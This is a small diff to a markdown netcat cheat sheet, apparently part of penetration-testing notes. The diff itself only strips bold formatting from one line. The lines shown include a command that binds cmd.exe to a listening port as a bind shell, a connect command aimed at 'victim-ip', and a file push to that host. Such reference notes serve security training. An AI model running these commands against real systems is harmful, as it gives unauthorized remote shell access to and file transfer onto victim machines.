@@ -5,7 +5,7 @@
 * Connect to send file: `nc -nv victim-ip 4444 < wget.exe`
 
 ## Bind shell
-* Listen and bind remote traffic to shell: `nc -nlvp 4444 **-e cmd.exe**`
+* Listen and bind remote traffic to shell: `nc -nlvp 4444 -e cmd.exe`
 * Connect: `nc -nv victim-ip 4444`
 
 ## Bind reverse shell
